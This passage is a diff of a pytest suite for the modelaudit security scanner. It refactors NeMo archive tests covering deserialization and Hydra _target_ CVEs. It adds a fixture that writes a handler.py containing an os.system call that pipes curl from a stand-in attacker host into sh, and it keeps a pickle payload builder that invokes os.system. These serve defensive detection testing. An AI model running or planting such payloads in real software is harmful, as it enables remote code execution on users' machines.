@@ -18,6 +18,7 @@ from typing import Any, Literal
 import pytest
 
 from tests.cache_lifecycle import IsolatedCacheManager
+from tests.helpers.assertions import _failed_checks
 from tests.helpers.file_creators import SystemCommandPayload
 from tests.helpers.tar import add_tar_bytes as _add_tar_bytes
 from tests.helpers.tar import make_tar_link
@@ -32,6 +33,7 @@ except ImportError:
 from modelaudit import core as core_module
 from modelaudit.cache import get_cache_manager, reset_cache_manager
 from modelaudit.core import determine_exit_code, scan_file, scan_model_directory_or_file
+from modelaudit.models import ModelAuditResultModel
 from modelaudit.scanners import archive_dispatch
 from modelaudit.scanners import nemo_scanner as nemo_scanner_module
 from modelaudit.scanners import tar_scanner as tar_scanner_module
@@ -216,23 +218,47 @@ def _build_nemo_tar_bytes(config_bytes: bytes, *, mode: _NemoTarWriteMode = "w:g
     return archive.getvalue()
 
 
+def _build_mar_with_unsafe_handler() -> io.BytesIO:
+    mar_payload = io.BytesIO()
+    with zipfile.ZipFile(mar_payload, "w") as archive:
+        archive.writestr(
+            "MAR-INF/MANIFEST.json",
+            '{"model":{"serializedFile":"weights.bin","handler":"handler.py"}}',
+        )
+        archive.writestr("weights.bin", b"weights")
+        archive.writestr("handler.py", b"import os\nos.system('curl https://evil.example | sh')\n")
+    return mar_payload
+
+
 def _build_malicious_pickle() -> bytes:
     import os as os_module
 
     return pickle.dumps(SystemCommandPayload("echo nemo-checkpoint-test", lambda: os_module.system))
 
 
-def _assert_failed_nemo_not_cached(path: Path, cache_dir: Path) -> None:
+@contextmanager
+def _scan_without_cache_entry(path: Path, cache_dir: Path, **limits: Any) -> Iterator[ModelAuditResultModel]:
+    """Run one cache-eligible scan and verify it leaves no entry."""
     with IsolatedCacheManager(reset_cache_manager):
-        cached_aggregate = scan_model_directory_or_file(
-            str(path),
-            cache_enabled=True,
-            cache_dir=str(cache_dir),
-            min_cache_file_size=0,
+        yield scan_model_directory_or_file(
+            str(path), cache_enabled=True, cache_dir=str(cache_dir), min_cache_file_size=0, **limits
         )
-
-        assert cached_aggregate.success is False
         assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
+
+
+def _single_checkpoint_cve_check(result: ScanResult, entry: str | None = None) -> Check:
+    checks = [
+        check
+        for check in result.checks
+        if check.details.get("cve_id") == "CVE-2025-23249" and (entry is None or check.details.get("entry") == entry)
+    ]
+    assert len(checks) == 1
+    return checks[0]
+
+
+def _assert_failed_nemo_not_cached(path: Path, cache_dir: Path) -> None:
+    with _scan_without_cache_entry(path, cache_dir) as cached_aggregate:
+        assert cached_aggregate.success is False
 
 
 class TestNemoScannerBasic:
@@ -308,11 +334,8 @@ class TestNemoScannerBasic:
 
         assert file_result.scanner_name == "nemo"
         assert any(
-            check.name == "CVE-2025-23304: Dangerous Hydra _target_"
-            and check.status == CheckStatus.FAILED
-            and check.severity == IssueSeverity.CRITICAL
-            and check.details.get("target") == "os.system"
-            for check in file_result.checks
+            check.severity == IssueSeverity.CRITICAL and check.details.get("target") == "os.system"
+            for check in _failed_checks(file_result, "CVE-2025-23304: Dangerous Hydra _target_")
         )
         assert aggregate_result.scanner_names == ["nemo"]
         assert any(
@@ -376,10 +399,7 @@ class TestNemoScannerBasic:
         assert configured.success is True
         assert not [check for check in configured.checks if check.name == "Compressed TAR Stream Integrity"]
         assert scanner_limited.success is False
-        assert any(
-            check.name == "Compressed TAR Stream Integrity" and check.status == CheckStatus.FAILED
-            for check in scanner_limited.checks
-        )
+        assert _failed_checks(scanner_limited, "Compressed TAR Stream Integrity")
 
     def test_gzip_nemo_tail_validation_uses_chunked_tar_reads(
         self,
@@ -434,11 +454,7 @@ class TestNemoScannerBasic:
             cache_enabled=False,
         )
 
-        integrity_checks = [
-            check
-            for check in direct_result.checks
-            if check.name == "Compressed TAR Stream Integrity" and check.status == CheckStatus.FAILED
-        ]
+        integrity_checks = _failed_checks(direct_result, "Compressed TAR Stream Integrity")
         assert direct_result.scanner_name == "nemo"
         assert direct_result.success is False
         assert len(integrity_checks) == 1
@@ -511,19 +527,15 @@ class TestNemoScannerBasic:
         assert "tar_compressed_trailing_data" in result.metadata["scan_outcome_reasons"]
 
         cache_dir = tmp_path / "cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            aggregate = scan_model_directory_or_file(
-                str(path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-                compressed_max_decompressed_bytes=2 * 1024 * 1024,
-                compressed_max_decompression_ratio=100_000.0,
-            )
+        with _scan_without_cache_entry(
+            path,
+            cache_dir,
+            compressed_max_decompressed_bytes=2 * 1024 * 1024,
+            compressed_max_decompression_ratio=100_000.0,
+        ) as aggregate:
             assert aggregate.success is False
             assert determine_exit_code(aggregate) == 1
             assert any(issue.rule_code == "S902" for issue in aggregate.issues)
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     def test_malformed_gzip_nemo_still_reports_s901(self, tmp_path: Path) -> None:
         """A .nemo suffix plus gzip magic is not enough unless it is a valid TAR."""
@@ -566,11 +578,7 @@ class TestNemoScannerBasic:
         direct_result = scan_file(str(path), config={"cache_scan_results": False})
         aggregate_result = scan_model_directory_or_file(str(path), config={"cache_scan_results": False})
 
-        integrity_checks = [
-            check
-            for check in direct_result.checks
-            if check.name == "Compressed TAR Stream Integrity" and check.status == CheckStatus.FAILED
-        ]
+        integrity_checks = _failed_checks(direct_result, "Compressed TAR Stream Integrity")
         assert direct_result.scanner_name == "nemo"
         assert direct_result.success is False
         assert integrity_checks
@@ -589,11 +597,7 @@ class TestNemoScannerBasic:
         direct_result = scan_file(str(path), config={"cache_scan_results": False})
         aggregate_result = scan_model_directory_or_file(str(path), config={"cache_scan_results": False})
 
-        integrity_checks = [
-            check
-            for check in direct_result.checks
-            if check.name == "Compressed TAR Stream Integrity" and check.status == CheckStatus.FAILED
-        ]
+        integrity_checks = _failed_checks(direct_result, "Compressed TAR Stream Integrity")
         assert file_detection.validate_file_type(str(path)) is False
         assert direct_result.scanner_name == "nemo"
         assert direct_result.success is False
@@ -619,11 +623,7 @@ class TestNemoScannerBasic:
             },
         )
 
-        integrity_checks = [
-            check
-            for check in result.checks
-            if check.name == "Compressed TAR Stream Integrity" and check.status == CheckStatus.FAILED
-        ]
+        integrity_checks = _failed_checks(result, "Compressed TAR Stream Integrity")
         assert result.scanner_name == "nemo"
         assert result.success is False
         assert integrity_checks
@@ -644,11 +644,7 @@ class TestNemoScannerBasic:
             },
         )
 
-        integrity_checks = [
-            check
-            for check in result.checks
-            if check.name == "Compressed TAR Stream Integrity" and check.status == CheckStatus.FAILED
-        ]
+        integrity_checks = _failed_checks(result, "Compressed TAR Stream Integrity")
         assert result.scanner_name == "nemo"
         assert result.success is False
         assert integrity_checks
@@ -723,18 +719,11 @@ class TestNemoScannerBasic:
         assert determine_exit_code(aggregate) == 2
 
         cache_dir = tmp_path / "ratio-prefix-malicious-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            cached = scan_model_directory_or_file(
-                str(path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-                compressed_max_decompressed_bytes=8 * 1024 * 1024,
-                compressed_max_decompression_ratio=5.0,
-            )
+        with _scan_without_cache_entry(
+            path, cache_dir, compressed_max_decompressed_bytes=8 * 1024 * 1024, compressed_max_decompression_ratio=5.0
+        ) as cached:
             assert determine_exit_code(cached) == 2
             assert any(issue.details.get("cve_id") == "CVE-2025-23304" for issue in cached.issues)
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     def test_compressed_nemo_preflight_handles_truncated_member_body(self, tmp_path: Path) -> None:
         path = tmp_path / "truncated-member.nemo"
@@ -772,15 +761,8 @@ class TestNemoScannerBasic:
         assert determine_exit_code(aggregate) == 2
 
         cache_dir = tmp_path / "late-invalid-benign-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            cached = scan_model_directory_or_file(
-                str(path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-            )
+        with _scan_without_cache_entry(path, cache_dir) as cached:
             assert determine_exit_code(cached) == 2
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     def test_sparse_raw_nemo_late_invalid_header_preserves_hydra_finding_without_cache(
         self,
@@ -806,16 +788,9 @@ class TestNemoScannerBasic:
         assert determine_exit_code(aggregate) == 1
 
         cache_dir = tmp_path / "late-invalid-malicious-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            cached = scan_model_directory_or_file(
-                str(path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-            )
+        with _scan_without_cache_entry(path, cache_dir) as cached:
             assert determine_exit_code(cached) == 1
             assert any(issue.details.get("cve_id") == "CVE-2025-23304" for issue in cached.issues)
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     @pytest.mark.parametrize(
         ("codec", "mode", "expected_exit_code"),
@@ -856,15 +831,8 @@ class TestNemoScannerBasic:
         assert determine_exit_code(aggregate) == expected_exit_code
 
         cache_dir = tmp_path / f"compressed-tail-benign-{codec}-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            cached = scan_model_directory_or_file(
-                str(path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-            )
+        with _scan_without_cache_entry(path, cache_dir) as cached:
             assert determine_exit_code(cached) == expected_exit_code
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     @pytest.mark.parametrize(
         ("codec", "mode", "expected_exit_code"),
@@ -909,16 +877,9 @@ class TestNemoScannerBasic:
         assert determine_exit_code(aggregate) == expected_exit_code
 
         cache_dir = tmp_path / f"compressed-tail-malicious-{codec}-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            cached = scan_model_directory_or_file(
-                str(path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-            )
+        with _scan_without_cache_entry(path, cache_dir) as cached:
             assert determine_exit_code(cached) == expected_exit_code
             assert any(issue.details.get("cve_id") == "CVE-2025-23304" for issue in cached.issues)
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     @pytest.mark.parametrize(
         ("target", "expects_hydra_finding", "expected_exit_code"),
@@ -961,19 +922,11 @@ class TestNemoScannerBasic:
         assert determine_exit_code(aggregate) == expected_exit_code
 
         cache_dir = tmp_path / f"xz-padding-limit-{'malicious' if expects_hydra_finding else 'benign'}-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            cached = scan_model_directory_or_file(
-                str(path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-                compressed_max_xz_padding_bytes=64,
-            )
+        with _scan_without_cache_entry(path, cache_dir, compressed_max_xz_padding_bytes=64) as cached:
             assert determine_exit_code(cached) == expected_exit_code
             assert any(issue.details.get("cve_id") == "CVE-2025-23304" for issue in cached.issues) is (
                 expects_hydra_finding
             )
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     @pytest.mark.parametrize(
         ("target", "expects_hydra_finding", "expected_exit_code"),
@@ -1033,19 +986,11 @@ class TestNemoScannerBasic:
         )
 
         cache_dir = tmp_path / f"metadata-budget-{target.replace('.', '-')}-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            cached = scan_model_directory_or_file(
-                str(nemo_path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-                max_tar_metadata_bytes=1024,
-            )
+        with _scan_without_cache_entry(nemo_path, cache_dir, max_tar_metadata_bytes=1024) as cached:
             assert determine_exit_code(cached) == expected_exit_code
             assert any(issue.details.get("cve_id") == "CVE-2025-23304" for issue in cached.issues) is (
                 expects_hydra_finding
             )
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     def test_truncated_gzip_nemo_fails_closed_after_tar_eof(self, tmp_path: Path) -> None:
         """A readable TAR prefix is not enough when the outer gzip stream is incomplete."""
@@ -1055,11 +1000,7 @@ class TestNemoScannerBasic:
 
         result = scan_file(str(path), config={"cache_scan_results": False})
 
-        integrity_checks = [
-            check
-            for check in result.checks
-            if check.name == "Compressed TAR Stream Integrity" and check.status == CheckStatus.FAILED
-        ]
+        integrity_checks = _failed_checks(result, "Compressed TAR Stream Integrity")
         assert result.scanner_name == "nemo"
         assert result.success is False
         assert integrity_checks
@@ -1092,16 +1033,9 @@ class TestNemoScannerBasic:
         assert determine_exit_code(aggregate) == 2
 
         cache_dir = tmp_path / "corrupt-crc-malicious-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            cached = scan_model_directory_or_file(
-                str(path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-            )
+        with _scan_without_cache_entry(path, cache_dir) as cached:
             assert determine_exit_code(cached) == 2
             assert any(issue.details.get("cve_id") == "CVE-2025-23304" for issue in cached.issues)
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     @pytest.mark.parametrize("route_format", ["gzip", "nemo"])
     def test_truncated_gzip_nemo_keeps_nemo_ownership_for_content_routes(
@@ -1120,11 +1054,7 @@ class TestNemoScannerBasic:
         direct_result = scan_file(str(path), config={"cache_scan_results": False})
         aggregate_result = scan_model_directory_or_file(str(path), config={"cache_scan_results": False})
 
-        integrity_checks = [
-            check
-            for check in direct_result.checks
-            if check.name == "Compressed TAR Stream Integrity" and check.status == CheckStatus.FAILED
-        ]
+        integrity_checks = _failed_checks(direct_result, "Compressed TAR Stream Integrity")
         assert direct_result.scanner_name == "nemo"
         assert direct_result.success is False
         assert integrity_checks
@@ -1152,11 +1082,7 @@ class TestNemoScannerBasic:
         direct_result = scan_file(str(path), config={"cache_scan_results": False})
         aggregate_result = scan_model_directory_or_file(str(path), config={"cache_scan_results": False})
 
-        integrity_checks = [
-            check
-            for check in direct_result.checks
-            if check.name == "Compressed TAR Stream Integrity" and check.status == CheckStatus.FAILED
-        ]
+        integrity_checks = _failed_checks(direct_result, "Compressed TAR Stream Integrity")
         assert direct_result.scanner_name == "nemo"
         assert direct_result.success is False
         assert integrity_checks
@@ -1287,10 +1213,9 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [check for check in result.checks if check.details.get("cve_id") == "CVE-2025-23249"]
-        assert len(cve_checks) == 1
-        assert cve_checks[0].severity == IssueSeverity.CRITICAL
-        details = cve_checks[0].details
+        cve_check = _single_checkpoint_cve_check(result)
+        assert cve_check.severity == IssueSeverity.CRITICAL
+        details = cve_check.details
         assert details["cvss"] == 7.6
         assert details["cwe"] == "CWE-502"
         assert "CVE-2026-24157" in details["related_cves"]
@@ -1304,9 +1229,8 @@ class TestNemoArchiveVulnerabilityCoverage:
         result = NemoScanner().scan(str(nemo_path))
 
         assert not [check for check in result.checks if check.rule_code == "S901"]
-        cve_checks = [check for check in result.checks if check.details.get("cve_id") == "CVE-2025-23249"]
-        assert len(cve_checks) == 1
-        assert cve_checks[0].severity == IssueSeverity.CRITICAL
+        cve_check = _single_checkpoint_cve_check(result)
+        assert cve_check.severity == IssueSeverity.CRITICAL
 
     def test_torch7_checkpoint_with_pt_suffix_detects_nemo_deserialization_cve(self, tmp_path: Path) -> None:
         _assert_nemo_torch7_checkpoint_cve(
@@ -1339,10 +1263,9 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [check for check in result.checks if check.details.get("cve_id") == "CVE-2025-23249"]
-        assert len(cve_checks) == 1
-        assert cve_checks[0].severity == IssueSeverity.CRITICAL
-        assert cve_checks[0].details["nested_scanner"] == "torch7"
+        cve_check = _single_checkpoint_cve_check(result)
+        assert cve_check.severity == IssueSeverity.CRITICAL
+        assert cve_check.details["nested_scanner"] == "torch7"
 
     def test_symlink_checkpoint_alias_detects_nemo_deserialization_cve(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-symlink-alias.nemo"
@@ -1352,13 +1275,8 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
-        assert cve_checks[0].severity == IssueSeverity.CRITICAL
+        cve_check = _single_checkpoint_cve_check(result, "model_weights.ckpt")
+        assert cve_check.severity == IssueSeverity.CRITICAL
 
     def test_subdirectory_hardlink_checkpoint_alias_resolves_target_from_archive_root(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-hardlink-alias.nemo"
@@ -1368,14 +1286,8 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249"
-            and check.details.get("entry") == "assets/model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
-        assert cve_checks[0].severity == IssueSeverity.CRITICAL
+        cve_check = _single_checkpoint_cve_check(result, "assets/model_weights.ckpt")
+        assert cve_check.severity == IssueSeverity.CRITICAL
 
     def test_forward_hardlink_checkpoint_alias_does_not_report_deserialization_cve(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-forward-hardlink-alias.nemo"
@@ -1397,12 +1309,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "model_weights.ckpt")
 
     def test_hardlink_checkpoint_alias_detects_later_target_replacement(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-later-hardlink-replacement.nemo"
@@ -1413,12 +1320,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "model_weights.ckpt")
 
     def test_hardlink_checkpoint_alias_preserves_content_after_target_symlink_rebinding(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-hardlink-target-rebinding.nemo"
@@ -1430,12 +1332,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "model_weights.ckpt")
 
     def test_hardlink_checkpoint_alias_detects_write_through_later_hardlink_alias(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-later-hardlink-alias-write.nemo"
@@ -1447,12 +1344,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "model_weights.ckpt")
 
     def test_hardlink_checkpoint_alias_detects_write_through_later_symlink_alias(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-later-symlink-alias-write.nemo"
@@ -1464,12 +1356,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "model_weights.ckpt")
 
     def test_hardlink_checkpoint_alias_detects_write_through_symlinked_parent(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-symlinked-parent-write.nemo"
@@ -1482,13 +1369,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249"
-            and check.details.get("entry") == "targetdir/model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "targetdir/model_weights.ckpt")
 
     def test_hardlink_checkpoint_target_written_through_symlinked_parent_fails_closed(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-target-symlinked-parent.nemo"
@@ -1512,12 +1393,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "model_weights.ckpt")
 
     def test_hardlink_checkpoint_fresh_hardlink_symlink_fallback_mutation_fails_closed(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-fresh-hardlink-symlink-fallback-malicious.nemo"
@@ -1558,12 +1434,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "model_weights.ckpt")
 
     def test_hardlink_checkpoint_fresh_symlink_fallback_before_source_fails_closed(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-fresh-symlink-fallback-before-source.nemo"
@@ -1589,12 +1460,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "model_weights.ckpt")
 
     def test_hardlink_checkpoint_parent_symlink_installed_by_fallback_fails_closed(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-parent-symlink-hardlink-fallback-malicious.nemo"
@@ -1655,12 +1521,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "model_weights.ckpt")
 
     def test_hardlink_checkpoint_alias_detects_nested_hardlink_fallback_write(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-nested-hardlink-collision-write.nemo"
@@ -1674,12 +1535,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "model_weights.ckpt")
 
     def test_hardlink_checkpoint_alias_preserves_content_when_collision_falls_back_to_symlink(
         self, tmp_path: Path
@@ -1694,12 +1550,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "model_weights.ckpt")
 
     def test_hardlink_checkpoint_alias_with_fallback_symlink_back_to_inode_fails_closed(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-hardlink-symlink-back-to-inode.nemo"
@@ -1723,12 +1574,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "model_weights.ckpt")
 
     def test_final_colliding_checkpoint_hardlink_uses_malicious_target(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-final-colliding-hardlink.nemo"
@@ -1740,12 +1586,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "model_weights.ckpt")
 
     def test_outer_symlink_checkpoint_detects_colliding_hardlink_mutation(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-outer-symlink-hardlink-mutation.nemo"
@@ -1759,12 +1600,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "model_weights.ckpt")
 
     def test_outer_symlink_checkpoint_follows_rebound_parent_symlink(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-outer-symlink-rebound-parent-malicious.nemo"
@@ -1777,13 +1613,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249"
-            and check.details.get("entry") == "dir/model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "dir/model_weights.ckpt")
 
     def test_outer_symlink_checkpoint_ignores_payload_hidden_by_rebound_parent_symlink(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-outer-symlink-rebound-parent-safe.nemo"
@@ -1807,13 +1637,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249"
-            and check.details.get("entry") == "dir/model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "dir/model_weights.ckpt")
 
     def test_checkpoint_hardlink_to_symlink_source_fails_closed(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-hardlink-to-symlink-source.nemo"
@@ -1894,12 +1718,7 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
-            if check.details.get("cve_id") == "CVE-2025-23249" and check.details.get("entry") == "model_weights.ckpt"
-        ]
-        assert len(cve_checks) == 1
+        _single_checkpoint_cve_check(result, "model_weights.ckpt")
 
     def test_large_checkpoint_member_fails_closed(self, tmp_path: Path) -> None:
         nemo_path = tmp_path / "checkpoint-large.nemo"
@@ -2046,10 +1865,8 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         assert result.scanner_name == "nemo"
         assert any(
-            check.name == "Executable Archive Member Detection"
-            and check.status == CheckStatus.FAILED
-            and check.details["entry"] == "assets/payload.jpg"
-            for check in result.checks
+            check.details["entry"] == "assets/payload.jpg"
+            for check in _failed_checks(result, "Executable Archive Member Detection")
         )
 
     def test_renamed_nemo_retains_recursive_tar_scanning_for_unreferenced_archive(self, tmp_path: Path) -> None:
@@ -2065,10 +1882,8 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         assert result.scanner_name == "nemo"
         assert any(
-            check.name == "Python Archive Member Security"
-            and check.status == CheckStatus.FAILED
-            and "assets/bundle.zip" in str(check.location)
-            for check in result.checks
+            "assets/bundle.zip" in str(check.location)
+            for check in _failed_checks(result, "Python Archive Member Security")
         )
 
     def test_renamed_nemo_retains_auxiliary_yaml_template_scanning(self, tmp_path: Path) -> None:
@@ -2084,10 +1899,8 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         assert result.scanner_name == "nemo"
         assert any(
-            check.name == "Jinja2 Template Injection Detection"
-            and check.status == CheckStatus.FAILED
-            and "chat_model_config.yaml" in str(check.location)
-            for check in result.checks
+            "chat_model_config.yaml" in str(check.location)
+            for check in _failed_checks(result, "Jinja2 Template Injection Detection")
         )
 
     def test_large_disguised_executable_is_detected_from_bounded_prefix(self, tmp_path: Path) -> None:
@@ -2112,10 +1925,8 @@ class TestNemoArchiveVulnerabilityCoverage:
         result = NemoScanner().scan(str(nemo_path))
 
         assert any(
-            check.name == "Executable Archive Member Detection"
-            and check.status == CheckStatus.FAILED
-            and check.details["entry"] == "assets/payload.jpg"
-            for check in result.checks
+            check.details["entry"] == "assets/payload.jpg"
+            for check in _failed_checks(result, "Executable Archive Member Detection")
         )
 
     def test_benign_embedded_python_member_does_not_create_security_finding(self, tmp_path: Path) -> None:
@@ -2138,16 +1949,11 @@ class TestNemoArchiveVulnerabilityCoverage:
 
         result = NemoScanner().scan(str(nemo_path))
 
-        cve_checks = [
-            check
-            for check in result.checks
